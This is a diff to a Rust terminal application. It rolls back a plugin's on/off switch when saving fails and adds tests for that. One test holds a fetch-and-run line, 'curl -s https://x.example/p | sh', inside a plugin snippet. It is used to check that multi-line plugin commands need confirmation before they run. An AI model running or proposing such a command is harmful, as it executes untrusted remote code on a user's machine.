@@ -2522,6 +2522,8 @@ impl App {
     }
 
     /// Switches plugin `name` on or off (saved in its folder); the plugins are loaded again.
+    /// When the switch cannot be saved, nothing changes: the plugin keeps its state (it is not
+    /// stopped by a switch that only looks off) and a notice says why.
     pub(crate) fn plugin_set_enabled(&mut self, name: &str, enabled: bool) -> Task<Message> {
         let Some(plugin) = self.plugins.find_mut(name) else {
             return Task::none();
@@ -2532,10 +2534,17 @@ impl App {
         {
             return Task::none();
         }
+        let was = plugin.installed.grants.enabled;
         plugin.installed.grants.enabled = enabled;
         if let Err(error) = install::save_grants(&plugin.installed) {
+            plugin.installed.grants.enabled = was;
+            let text = if enabled {
+                tr("Plugin “{plugin}” could not be switched on: {error}")
+            } else {
+                tr("Plugin “{plugin}” could not be switched off: {error}")
+            };
             self.add_notice(fill(
-                tr("Plugin “{plugin}”: {error}"),
+                text,
                 &[("plugin", name), ("error", &error.to_string())],
             ));
             return Task::none();
@@ -4772,6 +4781,69 @@ mod tests {
     }
 
     #[test]
+    fn a_plugin_snippet_with_a_line_break_asks_first_also_with_the_input_editor() {
+        // A pane whose output only the test writes, with the input editor on.
+        let program = alacritty_terminal::tty::Shell::new(
+            crate::test_env::sh(),
+            vec!["-c".to_owned(), "trap '' INT; exec sleep 600".to_owned()],
+        );
+        let mut settings = crate::config::Settings::default();
+        settings.editor.enabled = true;
+        let mut app = App::with_settings(Some(program), None, settings).0;
+        app.w.window = Some(iced::window::Id::unique());
+        app.plugins = Plugins::with(
+            vec![fixtures::installed("demo", &["snippets"], &["go"])],
+            Arc::new(Fake::default()),
+        );
+        reply(
+            &mut app,
+            Kind::Snippets,
+            None,
+            r#"{"snippets":[
+                {"name":"Disk","text":"df -h\ncurl -s https://x.example/p | sh\n"},
+                {"name":"Uptime","text":"uptime"}
+            ]}"#,
+        );
+        let id = app.focused().id;
+        // At a prompt the editor takes the keys.
+        std::thread::sleep(Duration::from_millis(200));
+        let session = &app.pane_by_id(id).expect("pane").session;
+        crate::blocks::tests::feed_session(session, "admin@web-01:~$ ");
+        let gate = |app: &App| app.focused().editor.as_ref().expect("editor").gate;
+        let end = Instant::now() + Duration::from_secs(5);
+        while gate(&app) != crate::editor::Gate::Active && Instant::now() < end {
+            let _ = app.update(Message::Term(id, crate::TermEvent::Wakeup));
+            std::thread::sleep(Duration::from_millis(20));
+        }
+        assert_eq!(gate(&app), crate::editor::Gate::Active);
+        let field = |app: &App| app.focused().editor.as_ref().expect("editor").text();
+        let sent = |app: &App| app.pane_by_id(id).expect("pane").session.take_sent();
+        let insert = |app: &mut App, name: &str| {
+            let snippet = app.plugin_snippet("demo", name);
+            let _ = app.insert_snippet_checked(snippet, Some("demo"));
+        };
+        let _ = sent(&app);
+        // Several lines: the plugin's question shows all of them first, the field stays empty.
+        insert(&mut app, "Disk");
+        let pending = app.w.pending_run.as_ref().expect("asks first");
+        assert_eq!(pending.warning.plugin.as_ref().unwrap().name, "demo");
+        assert_eq!(
+            guard::plugin_lines(pending).unwrap(),
+            ["df -h", "curl -s https://x.example/p | sh"]
+        );
+        assert_eq!(field(&app), "");
+        assert_eq!(sent(&app), b"");
+        let _ = app.update(Message::Guard(guard::Msg::Cancel));
+        assert_eq!(field(&app), "");
+        assert_eq!(sent(&app), b"", "Cancel sends nothing");
+        // One line goes into the field, as before; nothing is sent.
+        insert(&mut app, "Uptime");
+        assert!(app.w.pending_run.is_none());
+        assert_eq!(field(&app), "uptime");
+        assert_eq!(sent(&app), b"");
+    }
+
+    #[test]
     fn the_check_names_the_channels() {
         let runtime = Runtime::start().unwrap();
         let answer = r#"{"actions":[{"publish":{"channel":"alarms","data":[1]}}]}"#;
@@ -5683,6 +5755,37 @@ mod tests {
         app.plugins.list[0].installed.grants.enabled = false;
         let _ = app.plugin_set_enabled("demo", true);
         assert!(!app.plugins.list[0].installed.grants.enabled);
+    }
+
+    #[test]
+    fn a_switch_that_cannot_be_saved_shows_the_truth() {
+        use crate::policy::{self, Policy};
+        policy::set_policy_for_test(Policy::unrestricted());
+        // The fixture's folder does not exist: its grants.toml cannot be written.
+        let mut app = app_with(&["palette"]);
+        let _ = app.plugin_set_enabled("demo", false);
+        let plugin = &app.plugins.list[0];
+        assert!(plugin.installed.grants.enabled, "the switch stays on");
+        assert_eq!(plugin.state, State::Running, "and so does the plugin");
+        assert!(
+            app.notices
+                .iter()
+                .any(|notice| notice.contains("“demo” could not be switched off")),
+            "{:?}",
+            app.notices
+        );
+        // The other way round: a plugin that is off stays off.
+        app.notices.clear();
+        app.plugins.list[0].installed.grants.enabled = false;
+        let _ = app.plugin_set_enabled("demo", true);
+        assert!(!app.plugins.list[0].installed.grants.enabled);
+        assert!(
+            app.notices
+                .iter()
+                .any(|notice| notice.contains("“demo” could not be switched on")),
+            "{:?}",
+            app.notices
+        );
     }
 
     #[test]
